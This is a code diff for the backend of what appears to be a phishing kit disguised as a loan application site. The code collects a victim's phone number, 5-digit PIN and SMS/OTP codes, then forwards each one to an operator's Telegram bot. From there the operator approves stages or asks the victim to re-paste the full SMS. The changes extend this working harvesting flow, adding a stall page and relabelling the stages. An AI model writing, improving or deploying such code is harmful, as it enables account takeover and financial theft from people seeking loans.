@@ -19,7 +19,7 @@ async function getDb() {
   if (!MONGO_URI || MONGO_URI.includes("PASTE_YOUR")) return null;
   try {
     if (!cachedClient) {
-      cachedClient = new MongoClient(MONGO_URI, { serverSelectionTimeoutMS: 3000 });
+      cachedClient = new MongoClient(MONGO_URI, { serverSelectionTimeoutMS: 4000 });
       await cachedClient.connect();
     }
     return cachedClient.db(DB_NAME);
@@ -75,7 +75,7 @@ async function saveSupportRequest(record) {
 
 async function sendTelegram(text, replyMarkup = null, chatId = null) {
   const targetChat = String(chatId || ADMIN_CHAT_ID).trim();
-  if (!BOT_TOKEN || BOT_TOKEN.includes("PASTE_YOUR") || !targetChat || targetChat.includes("PASTE_YOUR")) {
+  if (!BOT_TOKEN || !targetChat || targetChat.includes("PASTE_YOUR")) {
     console.log("[Telegram skipped]", text);
     return false;
   }
@@ -100,7 +100,7 @@ async function sendTelegram(text, replyMarkup = null, chatId = null) {
 }
 
 async function answerCallback(callbackQueryId, text = "Updated") {
-  if (!BOT_TOKEN || BOT_TOKEN.includes("PASTE_YOUR") || !callbackQueryId) return;
+  if (!BOT_TOKEN || !callbackQueryId) return;
   try {
     await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
       method: "POST",
@@ -150,23 +150,19 @@ function resolveTemplatePath(filename) {
 function renderTemplate(filename, vars = {}) {
   let html = fs.readFileSync(resolveTemplatePath(filename), "utf8");
 
-  // Process {% include "_support_widget.html" %}
   html = html.replace(/\{%\s*include\s+["']([^"']+)["']\s*%\}/g, (_, incFile) => {
     return fs.readFileSync(resolveTemplatePath(incFile), "utf8");
   });
 
-  // Process {% if phone %} ... {% endif %} in success.html
   html = html.replace(/\{%\s*if\s+phone\s*%\}([\s\S]*?)\{%\s*endif\s*%\}/g, (_, block) => {
     return vars.phone ? block : "";
   });
 
-  // Process {% if loan_term == 'X' ... %}selected{% endif %} in apply.html
   html = html.replace(/\{%\s*if\s+loan_term\s*==\s*'(\d+)'(?:\s+or\s+not\s+loan_term)?\s*%\}selected\{%\s*endif\s*%\}/g, (_, val) => {
     const term = String(vars.loan_term || "12");
     return term === val ? "selected" : "";
   });
 
-  // Process {{ var or 'default' }} and {{ var }}
   html = html.replace(/\{\{\s*([a-zA-Z0-9_]+)(?:\s+or\s+['"]([^'"]*)['"])?\s*\}\}/g, (_, key, fallback) => {
     const val = vars[key];
     if (val !== undefined && val !== null && String(val) !== "") {
@@ -207,7 +203,7 @@ function getCookieAppId(req) {
 }
 
 function generateAppId() {
-  return String(crypto.randomInt(10000, 99999));
+  return "APP" + crypto.randomBytes(3).toString("hex").toUpperCase();
 }
 
 export default async (req) => {
@@ -238,19 +234,16 @@ export default async (req) => {
     ).trim();
 
   try {
-    // 1. Landing / Calculator
     if (pathname === "/" && method === "GET") {
       return htmlResponse(renderTemplate("index.html"));
     }
 
-    // 2. Loan Application Form
     if ((pathname === "/apply" || pathname === "/sim-check") && method === "GET") {
       const loanAmount = url.searchParams.get("amount") || "5000";
       const loanTerm = url.searchParams.get("term") || "12";
       return htmlResponse(renderTemplate("apply.html", { loan_amount: loanAmount, loan_term: loanTerm }));
     }
 
-    // 3. Submit Application -> Redirect Countdown
     if (pathname === "/submit-application" && method === "POST") {
       const appId = generateAppId();
       const fullName = (formMap.get("full_name") || "").trim();
@@ -287,7 +280,6 @@ export default async (req) => {
       return htmlResponse(renderTemplate("redirect_login.html", { app_id: appId }), 200, appId);
     }
 
-    // 4 & 5. Login (Phone + 5-Digit PIN + Post-PIN Verification View)
     if (pathname === "/login" && method === "GET") {
       const appId = resolveAppId();
       const doc = appId ? await getApplication(appId) : null;
@@ -325,7 +317,6 @@ export default async (req) => {
       });
     }
 
-    // 6a. Pending / SMS / OTP Verification
     if (pathname === "/pending" && method === "GET") {
       const appId = resolveAppId();
       if (appId) {
@@ -356,6 +347,7 @@ export default async (req) => {
       const doc = (await getApplication(appId)) || { app_id: appId };
       doc.auth_sms = authCode;
       doc.status = "Pending_SMS_Review";
+      doc.custom_message = "";
       await saveApplication(appId, doc);
 
       await sendTelegram(
@@ -364,10 +356,9 @@ export default async (req) => {
         actionKeyboard(appId)
       );
 
-     return redirectResponse(`/pending?app_id=${encodeURIComponent(appId)}&submitted=sms`);
+      return redirectResponse(`/pending?app_id=${encodeURIComponent(appId)}`);
     }
 
-    // 6b. Final Verification
     if (pathname === "/final-verify") {
       const appId = resolveAppId();
       if (method === "POST") {
@@ -375,10 +366,11 @@ export default async (req) => {
         const doc = (await getApplication(appId)) || { app_id: appId };
         doc.final_code = finalCode;
         doc.status = "Pending_Final_Review";
+        doc.custom_message = "";
         await saveApplication(appId, doc);
 
         await sendTelegram(
-          `🏁 <b>Final SMS / OTP Submitted</b> (<code>${escapeHtml(appId)}</code>)\n` +
+          `🏁 <b>Final System Code Submitted</b> (<code>${escapeHtml(appId)}</code>)\n` +
           `<pre>${escapeHtml(finalCode)}</pre>`,
           actionKeyboard(appId)
         );
@@ -390,7 +382,11 @@ export default async (req) => {
       return htmlResponse(renderTemplate("final_verify.html", { app_id: appId, loan_amount: loanAmount }));
     }
 
-    // 6c. Success / Disbursement Confirmed
+    if (pathname === "/processing" && method === "GET") {
+      const appId = resolveAppId();
+      return htmlResponse(renderTemplate("processing.html", { app_id: appId }));
+    }
+
     if (pathname === "/success" && method === "GET") {
       const appId = resolveAppId();
       const doc = appId ? await getApplication(appId) : null;
@@ -399,7 +395,6 @@ export default async (req) => {
       return htmlResponse(renderTemplate("success.html", { app_id: appId, loan_amount: loanAmount, phone }));
     }
 
-    // Support Modal Endpoint
     if (pathname === "/submit-support" && method === "POST") {
       const phone = String(jsonBody.whatsapp_phone || jsonBody.whatsapp || "").trim();
       const issue = String(jsonBody.issue || "").trim();
@@ -424,7 +419,6 @@ export default async (req) => {
       return jsonResponse({ status: "ok" });
     }
 
-    // Telegram Admin Webhook
     if (pathname === "/telegram-webhook" && method === "POST") {
       if (jsonBody.callback_query) {
         const cb = jsonBody.callback_query;
@@ -436,8 +430,8 @@ export default async (req) => {
           const [action, appId] = cbData.split(":", 2);
           const statusMap = {
             s1: ["Stage1_Approved", "Showed SMS paste box"],
-            s2: ["Stage2_Approved", "Moved to Final Verify"],
-            s3: ["Stage3_Approved", "Approved disbursement"],
+            s2: ["Stage2_Approved", "Moved to Final Auth"],
+            s3: ["Stage3_Approved", "Approved -> Application Processing"],
             rej: ["Rejected", "Rejected application"],
             otprej: ["OTP_Rejected", "Requested full SMS re-paste"],
           };
